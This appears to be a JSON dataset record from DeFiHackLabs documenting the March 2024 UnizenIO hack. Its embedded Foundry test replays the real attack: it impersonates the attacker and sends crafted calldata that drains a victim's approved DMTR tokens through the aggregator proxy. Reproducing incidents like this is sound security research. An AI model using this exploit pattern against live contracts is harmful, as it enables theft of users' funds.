@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240301_unizenio",
+  "slug": "unizenio_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "UnizenIO",
+  "attack_date": "2024-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "UnizenIO - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n// @KeyInfo - Total Lost : ~2M USD$\n// Attacker : https://etherscan.io/address/0x2ad8aed847e8d4d3da52aabb7d0f5c25729d10df\n// Vulnerable Contract : (Unizen: Trade Aggregator Proxy) https://etherscan.io/address/0xd3f64baa732061f8b3626ee44bab354f854877ac\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x923d1d63a1165ebd3521516f6d22d015f2e1b4b22d5dc954152b6c089c765fcd ( one of the transactions)\n\n// @Analysis\n// https://twitter.com/SlowMist_Team/status/1766311510362734824\n// It's an unverified contract.\n\ncontract UniZenIOTest is Test {\n    address victim = address(0x7feAeE6094B8B630de3F7202d04C33f3BDC3828a);\n    address attacker = address(0x2aD8aed847e8d4D3da52AaBB7d0f5c25729D10df);\n    address aggregator_proxy = address(0xd3f64BAa732061F8B3626ee44bab354f854877AC);\n    IERC20 DMTR = IERC20(0x51cB253744189f11241becb29BeDd3F1b5384fdB);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_393_769);\n\n        emit log_named_uint(\"Before attack, victim DMTR amount (in ether)\", DMTR.balanceOf(victim) / 1 ether);\n        emit log_named_uint(\n            \"Before attack, victim approved DMTR amount (in ether) on UnizenAggregator\",\n            DMTR.allowance(victim, address(aggregator_proxy)) / 1 ether\n        );\n    }\n\n    function testExploit() public {\n        vm.startPrank(attacker);\n        aggregator_proxy.call{value: 1}(\n            hex\"1ef29a02000000000000000000000000000000000000000000000000000000000000004000000000000000000000000000000000000000000000000000000000000001a00000000000000000000000002ad8aed847e8d4d3da52aabb7d0f5c25729d10df000000000000000000000000000000000000000000000000000000000000000000000000000000000000000051cb253744189f11241becb29bedd3f1b5384fdb000000000000000000000000000000000000000000000000000000000000000100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000297963e6c9965e0000000000000000000000000000000000000000000000000000000000000012000000000000000000000000000000000000000000000000000000000000000110000000000000000000000000000000000000000000000000000000000000753000000000000000000000000000000000000000000000000000000000000000a554e495a454e2d434c49000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001000000000000000000000000000000000000000000000000000000000000002000000000000000000000000051cb253744189f11241becb29bedd3f1b5384fdb00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000060000000000000000000000000000000000000000000000000000000000000006423b872dd0000000000000000000000007feaee6094b8b630de3f7202d04c33f3bdc3828a000000000000000000000000d3f64baa732061f8b3626ee44bab354f854877ac0000000000000000000000000000000000000000000000023128cfbd15ed72f600000000000000000000000000000000000000000000000000000000\"\n        );\n        emit log_named_uint(\"After attack, victim DMTR amount (in ether)\", DMTR.balanceOf(victim) / 1 ether);\n        emit log_named_uint(\n            \"After attack, victim approved DMTR amount (in ether) on UnizenAggregator\",\n            DMTR.allowance(victim, address(aggregator_proxy)) / 1 ether\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-03/UnizenIO_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/SlowMist_Team/status/1766311510362734824"
+    ]
+  }
+}
